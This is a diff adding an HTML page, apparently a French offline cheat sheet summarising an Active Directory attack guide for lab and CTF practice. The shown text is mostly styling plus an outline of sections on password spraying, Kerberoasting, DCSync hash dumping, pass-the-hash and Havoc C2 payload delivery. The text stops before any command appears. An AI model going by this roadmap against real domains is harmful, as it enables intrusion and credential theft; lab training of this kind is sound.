@@ -1,0 +1,1743 @@
+<!DOCTYPE html>
+
+<html lang="fr"><head><meta charset="utf-8"/><meta content="width=device-width,initial-scale=1" name="viewport"/><meta content="dark" name="color-scheme"/><meta content="Attacking Active Directory depuis Kali Linux — résumé intégral 56 sections, sommaire interactif, blocs de code copiables, hors ligne." name="description"/><title>Active Directory — THECyb0rg · 56 sections · Variables Kali · client evil-winrm-py</title><style>
+:root{color-scheme:dark;--bg:#090f15;--sidebar:#101820;--panel:#141c25;--panel2:#18232e;--edge:#2d3945;--copy:#95a6b8;--text:#d7e1ea;--muted:#a1adbb;--blue:#94c6ff;--font:1;--sidebarw:304px}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth;scroll-padding-top:91px}
+body{background:var(--bg);color:var(--text);margin:0;font:calc(15px*var(--font))/1.77 -apple-system,BlinkMacSystemFont,"Segoe UI",Inter,sans-serif;overflow-x:hidden}
+button,input{font:inherit}button{cursor:pointer}a{color:var(--blue)}a:focus-visible,button:focus-visible,input:focus-visible,summary:focus-visible{outline:2px solid var(--blue);outline-offset:2px}
+#progress{height:3px;position:fixed;top:0;left:0;background:linear-gradient(90deg,#82c5ff,#b7a6ff);z-index:200;width:0}
+.sidebar{position:fixed;left:0;top:0;bottom:0;background:var(--sidebar);width:var(--sidebarw);z-index:85;display:flex;flex-direction:column;border-right:1px solid var(--edge)}
+.side-title{padding:22px 20px 18px;border-bottom:1px solid var(--edge);display:flex;align-items:center;gap:12px}
+.mark{width:38px;height:38px;border-radius:10px;display:grid;place-items:center;background:linear-gradient(140deg,#367fa8,#8266b0);font-family:ui-monospace,monospace;font-size:15px;font-weight:900;color:white;flex:none}
+.side-title strong{font-size:12px;color:#edf5ff;letter-spacing:.7px}.side-title p{font-size:11px;color:var(--muted);margin:1px 0 0}
+.outline-title{display:flex;justify-content:space-between;align-items:center;padding:15px 17px 10px;color:#9eabb8;letter-spacing:.1em;font-size:12px;font-weight:800}
+.outline-title button{border:1px solid #354353;background:#1b2936;color:#c2cbd5;border-radius:6px;padding:1px 7px;font-size:13px}
+.filter{width:calc(100% - 28px);margin:4px 14px 13px;border-radius:9px;padding:10px 11px;border:1px solid #354555;color:white;background:#1a2632;outline:none;font-size:13px}
+.side-scroll{overflow-y:auto;min-height:0;flex:1;scrollbar-color:#3e5161 transparent;scrollbar-width:thin;padding:0 10px 16px}
+.nav-group{margin:0 0 7px;border-radius:8px}
+.nav-group>summary{list-style:none;display:flex;align-items:center;gap:7px;font-size:12px;font-weight:750;line-height:1.45;color:#b6c6d6;padding:10px 8px;cursor:pointer;border-radius:7px}.nav-group>summary:hover{background:#1d2d3c}.nav-group>summary::-webkit-details-marker{display:none}.nav-group>summary:before{content:'▸';color:#8298aa;font-size:13px;transition:transform .15s}.nav-group[open]>summary:before{transform:rotate(90deg)}
+.navgroup-label{flex:1}.navgroup-count{color:#8aa0b6;border:1px solid #334354;border-radius:8px;font-size:10px;padding:0 5px}
+.nav-children{border-left:1px solid #2b3a4a;margin-left:14px;padding:1px 0 4px 6px}
+.nav-link{display:flex;align-items:start;gap:10px;color:#9caebb;line-height:1.4;text-decoration:none;padding:8px 8px;border-radius:6px;font-size:12px;min-width:0}.nav-link:hover,.nav-link.active{background:#20354a;color:#e5f2ff}.nav-link .nav-n{color:#7d98b5;font-size:11px;width:19px;flex:none}.nav-link .nav-caption{overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+.sidefoot{border-top:1px solid var(--edge);color:#8599ab;font-size:11px;padding:14px 19px}
+.main{margin-left:var(--sidebarw);min-width:0}.top{height:66px;position:sticky;top:0;z-index:60;border-bottom:1px solid var(--edge);background:rgba(9,15,21,.94);backdrop-filter:blur(12px);display:flex;align-items:center;justify-content:space-between;padding:0 clamp(14px,3vw,54px);gap:12px}.bread{font-size:12px;white-space:nowrap;text-overflow:ellipsis;overflow:hidden;color:#99aebe}.bread b{color:#e4edf5}.actions{display:flex;align-items:center;gap:8px;flex:none}.btn{border:1px solid #344557;background:#1b2835;color:#c5d6e5;border-radius:9px;padding:8px 11px;line-height:1.2;font-size:12px}.btn:hover{background:#26394b}.btn kbd{color:#a3b8ca;font:11px ui-monospace,monospace;border-radius:4px;background:#2a3743;padding:2px 5px}.menu{display:none}
+.wrap{margin:auto;max-width:1100px;padding:38px clamp(18px,3.8vw,60px) 90px}.hero{background:linear-gradient(127deg,#162534,#141b2a 65%,#211d32);border:1px solid #324253;border-radius:19px;padding:34px 36px 30px;margin:0 0 38px}.eyebrow{letter-spacing:.16em;text-transform:uppercase;color:#94c8ed;font-size:11px;font-weight:750}.hero h1{color:#f0f6fc;font-size:clamp(28px,3.2vw,40px);line-height:1.18;letter-spacing:-.03em;margin:11px 0 12px}.hero p{color:#bbcbd8;line-height:1.65;font-size:14px;max-width:790px;margin:0}.herobar{display:flex;flex-wrap:wrap;gap:10px;margin-top:23px}.tag{color:#d9e9f5;border:1px solid #415669;background:#203246;border-radius:100px;padding:5px 11px;font-size:11px}.quicklinks{display:flex;flex-wrap:wrap;gap:7px;margin-top:20px}.quicklinks a{color:#bde0ff;background:#203043;border:1px solid #354a60;border-radius:8px;padding:5px 9px;font-size:11px;text-decoration:none}.quicklinks a:hover{background:#314c66}
+.doc{max-width:100%;min-width:0;font-size:calc(15px*var(--font))}.doc>h1{display:none}.doc h2{font-size:clamp(22px,2.25vw,30px);color:#e9f2fb;line-height:1.35;letter-spacing:-.02em;border-bottom:1px solid #35404b;padding-bottom:13px;margin:48px 0 18px}.doc h3{font-size:clamp(17px,1.5vw,20px);color:#e5eff9;line-height:1.4;margin:30px 0 12px}.doc p{margin:13px 0 16px;color:#c9d4dd}.doc strong{color:#e6eef7}.doc em{color:#b4c8d9}.doc hr{border:0;border-top:1px solid #253542;margin:36px 0}.doc blockquote{border-left:3px solid #75b3ef;background:#162330;padding:13px 17px;margin:17px 0;border-radius:0 9px 9px 0}.doc blockquote p{margin:5px 0}.doc :not(pre)>code{color:#dce7f2;background:#1b2630;border:1px solid #293746;border-radius:5px;padding:2px 5px;font-size:.91em;overflow-wrap:anywhere}.doc ul,.doc ol{padding-left:25px}.doc li{padding:2px 0;line-height:1.65}.doc li::marker{color:#93b6d8}
+.doc table{border-collapse:separate;border-spacing:0;width:100%;border:1px solid #354456;border-radius:9px;overflow:hidden;margin:18px 0 25px;font-size:13px;display:block;overflow-x:auto;white-space:normal;max-width:100%}.doc thead{background:#1c2c3a}.doc th{color:#dfedfa;font-size:12.5px;text-align:left;font-weight:750}.doc th,.doc td{border-bottom:1px solid #2c3946;padding:11px 12px;vertical-align:top;min-width:80px}.doc tr:last-child td{border-bottom:0}.doc tr:nth-child(2n) td{background:#121c25}.doc td:first-child{color:#ccdfef}.doc table :not(pre)>code{white-space:normal}
+.cmd-reference{font:11px ui-monospace,SFMono-Regular,monospace;color:#9aafc4;margin:9px 0 4px}.cmd-anchor{display:block;position:relative;top:-85px}.cmd-box{border:1px solid #33404d;border-radius:12px;overflow:hidden;background:#151c25;margin:14px 0 23px;max-width:100%;min-width:0}.cmd-head{height:46px;background:#151c25;display:flex;align-items:center;gap:15px;border-bottom:1px solid #26313e;padding:0 13px}.dots{display:flex;gap:7px}.dots i{width:10px;height:10px;border-radius:50%;display:block}.dots i:nth-child(1){background:#ff5f57}.dots i:nth-child(2){background:#febc2e}.dots i:nth-child(3){background:#29c840}.language{color:#9aa8b7;font:12px ui-monospace,SFMono-Regular,monospace;text-transform:lowercase}.copy-code{display:flex;align-items:center;gap:5px;margin-left:auto;background:transparent;color:#aabbcb;border:0;border-radius:6px;padding:6px;font-size:12px}.copy-code:hover{color:white;background:#283849}.cmd-pre{padding:18px 22px;margin:0;overflow-x:auto;max-width:100%;font:12.5px/1.65 ui-monospace,SFMono-Regular,Consolas,"Liberation Mono",monospace;tab-size:4;white-space:pre;scrollbar-width:thin;scrollbar-color:#476178 transparent}.cmd-code{font:inherit;color:#e2e7ee}.phase-mark{padding:4px 0 4px 11px;border-left:3px solid #88beeb;color:#94c3e8;font-size:12px;letter-spacing:.06em;font-weight:800;margin-top:59px;text-transform:uppercase}.phase-mark+h2{margin-top:16px}.footer{border-top:1px solid #304052;margin-top:60px;padding-top:20px;font-size:12px;color:#9eacbd}.jumpback{position:fixed;bottom:22px;right:22px;width:42px;height:42px;display:none;border-radius:50%;background:#274059;border:1px solid #53718c;color:white;z-index:70}.jumpback.visible{display:block}
+#modal-bg{display:none;position:fixed;inset:0;background:rgba(0,0,0,.7);z-index:190;align-items:flex-start;justify-content:center;padding:10vh 12px 12px}#modal-bg.visible{display:flex}.modal{background:#141f2a;border:1px solid #3a5064;border-radius:14px;max-width:760px;width:100%;box-shadow:0 28px 95px rgba(0,0,0,.5);overflow:hidden}.modalheader{display:flex;align-items:center;gap:12px;border-bottom:1px solid #354657;padding:13px}.modalheader input{background:transparent;color:#eef6fd;outline:0;border:0;font-size:16px;flex:1;min-width:0}.modalclose{padding:5px 10px}.matchinfo{padding:9px 15px;color:#b2c3d1;font-size:12px;border-bottom:1px solid #283b4b}.matchlist{max-height:min(60vh,550px);overflow-y:auto;padding:8px}.match{display:block;text-align:left;width:100%;border:0;background:transparent;color:#cfdeea;padding:11px;border-radius:9px;cursor:pointer;font-size:12px;line-height:1.55}.match:hover{background:#283c51}.marksearch{animation:flash 2s ease}@keyframes flash{0%{background:#3f4c2b}100%{background:transparent}}
+#scrim{display:none}
+@media(max-width:1000px){:root{--sidebarw:265px}.wrap{padding:29px 30px 70px}.btn{padding:7px 8px}.btn kbd{display:none}}
+@media(max-width:760px){.sidebar{transform:translateX(-102%);transition:transform .2s;width:min(86vw,318px)}.sidebar.visible{transform:translateX(0)}#scrim.visible{display:block;position:fixed;inset:0;background:rgba(0,0,0,.7);z-index:80}.main{margin-left:0}.menu{display:block}.top{height:61px}.wrap{padding:20px 15px 60px}.hero{padding:23px 20px}.hero h1{font-size:29px}.btn .textbtn,.btn kbd{display:none}.doc h2{font-size:23px;overflow-wrap:anywhere}.doc h3{font-size:18px}.cmd-pre{font-size:11.2px;padding:13px 12px}.cmd-box{width:100%}.doc table{font-size:12px}.doc th,.doc td{padding:9px 8px}.phase-mark{margin-top:45px}}
+@media print{:root{color-scheme:light}body{background:white;color:#101a24;font-size:10pt!important}.sidebar,.top,#progress,.jumpback,.modal,#modal-bg,#scrim{display:none!important}.main{margin:0}.wrap{padding:0;max-width:none}.hero{background:#f5f7fa;border:1px solid #c3ced9}.hero h1,.doc h2,.doc h3,.doc strong,.doc p,.doc li,.hero p{color:#172331!important}.doc table{display:table;width:100%;font-size:8.5pt}.doc th,.doc td{background:white!important;color:#172331!important;border-color:#c4d0db}.doc blockquote{background:#eff4f8}.doc blockquote p{color:#172331}.doc :not(pre)>code{background:#f4f7fb;border-color:#d7e0e8;color:#25384d}.cmd-box{break-inside:avoid;border-color:#c4d1df;background:white}.cmd-head{display:none}.cmd-pre{white-space:pre-wrap;overflow-wrap:anywhere;background:#f4f7fa;color:#172331;font-size:8.5pt}.cmd-code,.cmd-code *{color:#172331!important;background:transparent!important}.phase-mark{color:#243c54!important}.footer{color:#44566b}}
+pre { line-height: 125%; }
+td.linenos .normal { color: inherit; background-color: transparent; padding-left: 5px; padding-right: 5px; }
+span.linenos { color: inherit; background-color: transparent; padding-left: 5px; padding-right: 5px; }
+td.linenos .special { color: #000000; background-color: #ffffc0; padding-left: 5px; padding-right: 5px; }
+span.linenos.special { color: #000000; background-color: #ffffc0; padding-left: 5px; padding-right: 5px; }
+.cmd-code .hll { background-color: #49483e }
+.cmd-code { background: #272822; color: #F8F8F2 }
+.cmd-code .c { color: #959077 } /* Comment */
+.cmd-code .err { color: #ED007E; background-color: #1E0010 } /* Error */
+.cmd-code .esc { color: #F8F8F2 } /* Escape */
+.cmd-code .g { color: #F8F8F2 } /* Generic */
+.cmd-code .k { color: #66D9EF } /* Keyword */
+.cmd-code .l { color: #AE81FF } /* Literal */
+.cmd-code .n { color: #F8F8F2 } /* Name */
+.cmd-code .o { color: #FF4689 } /* Operator */
+.cmd-code .x { color: #F8F8F2 } /* Other */
+.cmd-code .p { color: #F8F8F2 } /* Punctuation */
+.cmd-code .ch { color: #959077 } /* Comment.Hashbang */
+.cmd-code .cm { color: #959077 } /* Comment.Multiline */
+.cmd-code .cp { color: #959077 } /* Comment.Preproc */
+.cmd-code .cpf { color: #959077 } /* Comment.PreprocFile */
+.cmd-code .c1 { color: #959077 } /* Comment.Single */
+.cmd-code .cs { color: #959077 } /* Comment.Special */
+.cmd-code .gd { color: #FF4689 } /* Generic.Deleted */
+.cmd-code .ge { color: #F8F8F2; font-style: italic } /* Generic.Emph */
+.cmd-code .ges { color: #F8F8F2; font-weight: bold; font-style: italic } /* Generic.EmphStrong */
+.cmd-code .gr { color: #F8F8F2 } /* Generic.Error */
+.cmd-code .gh { color: #F8F8F2 } /* Generic.Heading */
+.cmd-code .gi { color: #A6E22E } /* Generic.Inserted */
+.cmd-code .go { color: #66D9EF } /* Generic.Output */
+.cmd-code .gp { color: #FF4689; font-weight: bold } /* Generic.Prompt */
+.cmd-code .gs { color: #F8F8F2; font-weight: bold } /* Generic.Strong */
+.cmd-code .gu { color: #959077 } /* Generic.Subheading */
+.cmd-code .gt { color: #F8F8F2 } /* Generic.Traceback */
+.cmd-code .kc { color: #66D9EF } /* Keyword.Constant */
+.cmd-code .kd { color: #66D9EF } /* Keyword.Declaration */
+.cmd-code .kn { color: #FF4689 } /* Keyword.Namespace */
+.cmd-code .kp { color: #66D9EF } /* Keyword.Pseudo */
+.cmd-code .kr { color: #66D9EF } /* Keyword.Reserved */
+.cmd-code .kt { color: #66D9EF } /* Keyword.Type */
+.cmd-code .ld { color: #E6DB74 } /* Literal.Date */
+.cmd-code .m { color: #AE81FF } /* Literal.Number */
+.cmd-code .s { color: #E6DB74 } /* Literal.String */
+.cmd-code .na { color: #A6E22E } /* Name.Attribute */
+.cmd-code .nb { color: #F8F8F2 } /* Name.Builtin */
+.cmd-code .nc { color: #A6E22E } /* Name.Class */
+.cmd-code .no { color: #66D9EF } /* Name.Constant */
+.cmd-code .nd { color: #A6E22E } /* Name.Decorator */
+.cmd-code .ni { color: #F8F8F2 } /* Name.Entity */
+.cmd-code .ne { color: #A6E22E } /* Name.Exception */
+.cmd-code .nf { color: #A6E22E } /* Name.Function */
+.cmd-code .nl { color: #F8F8F2 } /* Name.Label */
+.cmd-code .nn { color: #F8F8F2 } /* Name.Namespace */
+.cmd-code .nx { color: #A6E22E } /* Name.Other */
+.cmd-code .py { color: #F8F8F2 } /* Name.Property */
+.cmd-code .nt { color: #FF4689 } /* Name.Tag */
+.cmd-code .nv { color: #F8F8F2 } /* Name.Variable */
+.cmd-code .ow { color: #FF4689 } /* Operator.Word */
+.cmd-code .pm { color: #F8F8F2 } /* Punctuation.Marker */
+.cmd-code .w { color: #F8F8F2 } /* Text.Whitespace */
+.cmd-code .mb { color: #AE81FF } /* Literal.Number.Bin */
+.cmd-code .mf { color: #AE81FF } /* Literal.Number.Float */
+.cmd-code .mh { color: #AE81FF } /* Literal.Number.Hex */
+.cmd-code .mi { color: #AE81FF } /* Literal.Number.Integer */
+.cmd-code .mo { color: #AE81FF } /* Literal.Number.Oct */
+.cmd-code .sa { color: #E6DB74 } /* Literal.String.Affix */
+.cmd-code .sb { color: #E6DB74 } /* Literal.String.Backtick */
+.cmd-code .sc { color: #E6DB74 } /* Literal.String.Char */
+.cmd-code .dl { color: #E6DB74 } /* Literal.String.Delimiter */
+.cmd-code .sd { color: #E6DB74 } /* Literal.String.Doc */
+.cmd-code .s2 { color: #E6DB74 } /* Literal.String.Double */
+.cmd-code .se { color: #AE81FF } /* Literal.String.Escape */
+.cmd-code .sh { color: #E6DB74 } /* Literal.String.Heredoc */
+.cmd-code .si { color: #E6DB74 } /* Literal.String.Interpol */
+.cmd-code .sx { color: #E6DB74 } /* Literal.String.Other */
+.cmd-code .sr { color: #E6DB74 } /* Literal.String.Regex */
+.cmd-code .s1 { color: #E6DB74 } /* Literal.String.Single */
+.cmd-code .ss { color: #E6DB74 } /* Literal.String.Symbol */
+.cmd-code .bp { color: #F8F8F2 } /* Name.Builtin.Pseudo */
+.cmd-code .fm { color: #A6E22E } /* Name.Function.Magic */
+.cmd-code .vc { color: #F8F8F2 } /* Name.Variable.Class */
+.cmd-code .vg { color: #F8F8F2 } /* Name.Variable.Global */
+.cmd-code .vi { color: #F8F8F2 } /* Name.Variable.Instance */
+.cmd-code .vm { color: #F8F8F2 } /* Name.Variable.Magic */
+.cmd-code .il { color: #AE81FF } /* Literal.Number.Integer.Long */</style></head>
+<body><div id="progress"></div><div id="scrim"></div>
+<aside class="sidebar"><div class="side-title"><span class="mark">AD</span><div><strong>ACTIVE DIRECTORY</strong><p>THECyb0rg Lab · Document intégral</p></div></div><div class="outline-title">⌄   OUTLINE <div><button id="collapse" title="Replier">−</button><button id="expand" title="Développer">+</button></div></div><input class="filter" id="nav-filter" placeholder="Filtrer les 56 sections…" type="search"/><nav class="side-scroll" id="nav"><a class="nav-link" href="#intro">Accueil et contexte</a><details class="nav-group" open=""><summary><span class="navgroup-label">Présentation</span><span class="navgroup-count">4</span></summary><div class="nav-children"><a class="nav-link" href="#preparation-variables-kali"><span class="nav-n">0</span><span class="nav-caption">Préparation Kali · export</span></a><a class="nav-link" href="#1-objectif-et-contexte-du-document" title="1. Objectif et contexte du document"><span class="nav-n">01</span><span class="nav-caption">Objectif et contexte du document</span></a><a class="nav-link" href="#2-structure-generale-du-pdf" title="2. Structure générale du PDF"><span class="nav-n">02</span><span class="nav-caption">Structure générale du PDF</span></a><a class="nav-link" href="#3-outils-utilises-dans-le-document" title="3. Outils utilisés dans le document"><span class="nav-n">03</span><span class="nav-caption">Outils utilisés dans le document</span></a><a class="nav-link" href="#4-workflow-global-de-l-attaque" title="4. Workflow global de l’attaque"><span class="nav-n">04</span><span class="nav-caption">Workflow global de l’attaque</span></a></div></details><details class="nav-group" open=""><summary><span class="navgroup-label">Reconnaissance et découverte</span><span class="navgroup-count">11</span></summary><div class="nav-children"><a class="nav-link" href="#5-reconnaissance" title="5. Reconnaissance"><span class="nav-n">05</span><span class="nav-caption">Reconnaissance</span></a><a class="nav-link" href="#6-identify-potential-targets" title="6. Identify Potential Targets"><span class="nav-n">06</span><span class="nav-caption">Identify Potential Targets</span></a><a class="nav-link" href="#7-scan-du-domain-controller-avec-nmap" title="7. Scan du Domain Controller avec Nmap"><span class="nav-n">07</span><span class="nav-caption">Scan du Domain Controller avec Nmap</span></a><a class="nav-link" href="#8-ldap-avec-nmap" title="8. LDAP avec Nmap"><span class="nav-n">08</span><span class="nav-caption">LDAP avec Nmap</span></a><a class="nav-link" href="#9-unauthenticated-enumeration" title="9. Unauthenticated Enumeration"><span class="nav-n">09</span><span class="nav-caption">Unauthenticated Enumeration</span></a><a class="nav-link" href="#10-enumeration-des-utilisateurs-avec-windapsearch" title="10. Énumération des utilisateurs avec windapsearch"><span class="nav-n">10</span><span class="nav-caption">Énumération des utilisateurs avec windapsearch</span></a><a class="nav-link" href="#11-enumeration-des-groupes" title="11. Énumération des groupes"><span class="nav-n">11</span><span class="nav-caption">Énumération des groupes</span></a><a class="nav-link" href="#12-enumeration-des-spn" title="12. Énumération des SPN"><span class="nav-n">12</span><span class="nav-caption">Énumération des SPN</span></a><a class="nav-link" href="#13-verification-kerberoasting-avec-impacket" title="13. Vérification Kerberoasting avec Impacket"><span class="nav-n">13</span><span class="nav-caption">Vérification Kerberoasting avec Impacket</span></a><a class="nav-link" href="#14-verification-as-rep-roasting-avec-impacket" title="14. Vérification AS-REP Roasting avec Impacket"><span class="nav-n">14</span><span class="nav-caption">Vérification AS-REP Roasting avec Impacket</span></a><a class="nav-link" href="#15-smb-anonymous-open-share" title="15. SMB Anonymous / Open Share"><span class="nav-n">15</span><span class="nav-caption">SMB Anonymous / Open Share</span></a></div></details><details class="nav-group"><summary><span class="navgroup-label">Exploitation et accès initial</span><span class="navgroup-count">11</span></summary><div class="nav-children"><a class="nav-link" href="#16-exploitation" title="16. Exploitation"><span class="nav-n">16</span><span class="nav-caption">Exploitation</span></a><a class="nav-link" href="#17-creation-d-une-user-list" title="17. Création d’une User List"><span class="nav-n">17</span><span class="nav-caption">Création d’une User List</span></a><a class="nav-link" href="#18-password-spray-attack" title="18. Password Spray Attack"><span class="nav-n">18</span><span class="nav-caption">Password Spray Attack</span></a><a class="nav-link" href="#19-password-spray-via-smb" title="19. Password Spray via SMB"><span class="nav-n">19</span><span class="nav-caption">Password Spray via SMB</span></a><a class="nav-link" href="#20-password-spray-via-winrm" title="20. Password Spray via WinRM"><span class="nav-n">20</span><span class="nav-caption">Password Spray via WinRM</span></a><a class="nav-link" href="#21-kerberoast-attack" title="21. Kerberoast Attack"><span class="nav-n">21</span><span class="nav-caption">Kerberoast Attack</span></a><a class="nav-link" href="#22-cracking-du-ticket-kerberoast" title="22. Cracking du ticket Kerberoast"><span class="nav-n">22</span><span class="nav-caption">Cracking du ticket Kerberoast</span></a><a class="nav-link" href="#23-as-reproast-attack" title="23. AS-REProast Attack"><span class="nav-n">23</span><span class="nav-caption">AS-REProast Attack</span></a><a class="nav-link" href="#24-cracking-as-rep-avec-john" title="24. Cracking AS-REP avec John"><span class="nav-n">24</span><span class="nav-caption">Cracking AS-REP avec John</span></a><a class="nav-link" href="#25-initial-access-evil-winrm-py" title="25. Initial Access — Evil-WinRM-Py"><span class="nav-n">25</span><span class="nav-caption">Initial Access — Evil-WinRM-Py</span></a><a class="nav-link" href="#26-initial-access-metasploit-psexec" title="26. Initial Access — Metasploit PsExec"><span class="nav-n">26</span><span class="nav-caption">Initial Access — Metasploit PsExec</span></a></div></details><details class="nav-group"><summary><span class="navgroup-label">LDAP authentifié et BloodHound</span><span class="navgroup-count">5</span></summary><div class="nav-children"><a class="nav-link" href="#27-bloodhound-and-authenticated-enumeration" title="27. BloodHound and Authenticated Enumeration"><span class="nav-n">27</span><span class="nav-caption">BloodHound and Authenticated Enumeration</span></a><a class="nav-link" href="#28-authenticated-ldap-enumeration-computers" title="28. Authenticated LDAP Enumeration — Computers"><span class="nav-n">28</span><span class="nav-caption">Authenticated LDAP Enumeration — Computers</span></a><a class="nav-link" href="#29-unconstrained-delegation" title="29. Unconstrained Delegation"><span class="nav-n">29</span><span class="nav-caption">Unconstrained Delegation</span></a><a class="nav-link" href="#30-bloodhound-depuis-kali" title="30. BloodHound depuis Kali"><span class="nav-n">30</span><span class="nav-caption">BloodHound depuis Kali</span></a><a class="nav-link" href="#31-bloodhound-informations-collectees" title="31. BloodHound — informations collectées"><span class="nav-n">31</span><span class="nav-caption">BloodHound — informations collectées</span></a></div></details><details class="nav-group"><summary><span class="navgroup-label">DCSync, Responder et identifiants</span><span class="navgroup-count">7</span></summary><div class="nav-children"><a class="nav-link" href="#32-credential-harvest" title="32. Credential Harvest"><span class="nav-n">32</span><span class="nav-caption">Credential Harvest</span></a><a class="nav-link" href="#33-dcsync-attack" title="33. DCSync Attack"><span class="nav-n">33</span><span class="nav-caption">DCSync Attack</span></a><a class="nav-link" href="#34-dump-des-hashes-avec-impacket" title="34. Dump des hashes avec Impacket"><span class="nav-n">34</span><span class="nav-caption">Dump des hashes avec Impacket</span></a><a class="nav-link" href="#35-responder" title="35. Responder"><span class="nav-n">35</span><span class="nav-caption">Responder</span></a><a class="nav-link" href="#36-scenario-responder-http" title="36. Scénario Responder HTTP"><span class="nav-n">36</span><span class="nav-caption">Scénario Responder HTTP</span></a><a class="nav-link" href="#37-cracking-ntlmv2" title="37. Cracking NTLMv2"><span class="nav-n">37</span><span class="nav-caption">Cracking NTLMv2</span></a><a class="nav-link" href="#38-scenario-responder-smb" title="38. Scénario Responder SMB"><span class="nav-n">38</span><span class="nav-caption">Scénario Responder SMB</span></a></div></details><details class="nav-group"><summary><span class="navgroup-label">Mouvement latéral</span><span class="navgroup-count">4</span></summary><div class="nav-children"><a class="nav-link" href="#39-lateral-movement" title="39. Lateral Movement"><span class="nav-n">39</span><span class="nav-caption">Lateral Movement</span></a><a class="nav-link" href="#40-pass-the-hash-attack" title="40. Pass-The-Hash Attack"><span class="nav-n">40</span><span class="nav-caption">Pass-The-Hash Attack</span></a><a class="nav-link" href="#41-pth-contre-le-domain-controller" title="41. PTH contre le Domain Controller"><span class="nav-n">41</span><span class="nav-caption">PTH contre le Domain Controller</span></a><a class="nav-link" href="#42-powershell-remoting" title="42. PowerShell Remoting"><span class="nav-n">42</span><span class="nav-caption">PowerShell Remoting</span></a></div></details><details class="nav-group"><summary><span class="navgroup-label">Havoc et C2</span><span class="navgroup-count">7</span></summary><div class="nav-children"><a class="nav-link" href="#43-havoc-c2-framework" title="43. Havoc C2 Framework"><span class="nav-n">43</span><span class="nav-caption">Havoc C2 Framework</span></a><a class="nav-link" href="#44-configuration-havoc" title="44. Configuration Havoc"><span class="nav-n">44</span><span class="nav-caption">Configuration Havoc</span></a><a class="nav-link" href="#45-client-havoc" title="45. Client Havoc"><span class="nav-n">45</span><span class="nav-caption">Client Havoc</span></a><a class="nav-link" href="#46-generation-du-payload-havoc" title="46. Génération du payload Havoc"><span class="nav-n">46</span><span class="nav-caption">Génération du payload Havoc</span></a><a class="nav-link" href="#47-hebergement-du-payload" title="47. Hébergement du payload"><span class="nav-n">47</span><span class="nav-caption">Hébergement du payload</span></a><a class="nav-link" href="#48-delivery-du-payload-depuis-une-session-pth" title="48. Delivery du payload depuis une session PTH"><span class="nav-n">48</span><span class="nav-caption">Delivery du payload depuis une session PTH</span></a><a class="nav-link" href="#49-replication-vers-pc1-et-pc2" title="49. Réplication vers PC1 et PC2"><span class="nav-n">49</span><span class="nav-caption">Réplication vers PC1 et PC2</span></a></div></details><details class="nav-group"><summary><span class="navgroup-label">Synthèse et annexes de référence</span><span class="navgroup-count">7</span></summary><div class="nav-children"><a class="nav-link" href="#50-tableau-synthetique-des-attaques" title="50. Tableau synthétique des attaques"><span class="nav-n">50</span><span class="nav-caption">Tableau synthétique des attaques</span></a><a class="nav-link" href="#51-ports-importants-dans-le-scenario-ad" title="51. Ports importants dans le scénario AD"><span class="nav-n">51</span><span class="nav-caption">Ports importants dans le scénario AD</span></a><a class="nav-link" href="#52-commandes-cles-cheat-sheet" title="52. Commandes clés — cheat sheet"><span class="nav-n">52</span><span class="nav-caption">Commandes clés — cheat sheet</span></a><a class="nav-link" href="#53-checklist-pratique" title="53. Checklist pratique"><span class="nav-n">53</span><span class="nav-caption">Checklist pratique</span></a><a class="nav-link" href="#54-points-techniques-importants-du-document" title="54. Points techniques importants du document"><span class="nav-n">54</span><span class="nav-caption">Points techniques importants du document</span></a><a class="nav-link" href="#55-incoherences-coquilles-visibles-dans-le-pdf" title="55. Incohérences / coquilles visibles dans le PDF"><span class="nav-n">55</span><span class="nav-caption">Incohérences / coquilles visibles dans le PDF</span></a><a class="nav-link" href="#56-resume-final" title="56. Résumé final"><span class="nav-n">56</span><span class="nav-caption">Résumé final</span></a></div></details></nav><div class="sidefoot">56 sections · 106 blocs de code · Offline</div></aside>
+<div class="main"><header class="top"><button class="btn menu" id="openmenu" title="Ouvrir le sommaire" type="button">☰</button><span class="bread">Cheat Sheets / <b>Active Directory / THECyb0rg</b></span><div class="actions"><button class="btn" id="searchbtn" title="Rechercher dans la fiche">⌕ <span class="textbtn">Rechercher</span> <kbd>Ctrl K</kbd></button><button class="btn" id="fontminus" title="Réduire le texte">A−</button><button class="btn" id="fontplus" title="Agrandir le texte">A+</button><button class="btn" id="print" title="Imprimer / PDF">▣</button></div></header>
+<div class="wrap"><section class="hero" id="intro"><div class="eyebrow">OFFENSIVE OPS · KALI LINUX · OSCP / HTB / CTF</div><h1>Attacking Active Directory<br/><span style="color:#a9d0fb">THECyb0rg Lab</span></h1><p>Reproduction intégrale en HTML du résumé technique transmis : tableaux restructurés pour la lecture, commandes inchangées, workflow complet, errata et références du laboratoire. Le texte n’a pas été remplacé par un résumé abrégé.</p><div class="herobar"><span class="tag">56 sections d’origine</span><span class="tag">106 blocs techniques</span><span class="tag">Tableaux et checklists</span><span class="tag">100 % hors ligne</span></div><div class="quicklinks"><a href="#5-reconnaissance">Reconnaissance</a><a href="#18-password-spray-attack">Kerberos / Spray</a><a href="#30-bloodhound-depuis-kali">BloodHound</a><a href="#33-dcsync-attack">DCSync</a><a href="#43-havoc-c2-framework">Havoc</a><a href="#55-incoherences-coquilles-visibles-dans-le-pdf">Errata</a></div></section><article class="doc"><h1 class="anchor-heading" id="resume-technique-attacking-active-directory-ad-environment-from-kali-linux">Résumé technique — Attacking Active Directory (AD) Environment from Kali Linux</h1>
+<blockquote>
+<p><strong>Source :</strong> <code>Attacking Active Directory (AD) from Kali Linux(1).pdf</code><br/>
+<strong>Auteur :</strong> Seang Y Phuon / THECyb0rg Lab<br/>
+<strong>Sujet :</strong> Offensive Ops — attaque d’un environnement Active Directory depuis Kali Linux<br/>
+<strong>Format :</strong> résumé technique structuré en tableaux, commandes et workflow<br/>
+<strong>Remarque importante :</strong> les commandes ci-dessous reprennent le contenu du PDF et son environnement de laboratoire. Certaines lignes du PDF contiennent des incohérences typographiques ; elles sont signalées au lieu d’être corrigées silencieusement.</p>
+</blockquote>
+<hr/>
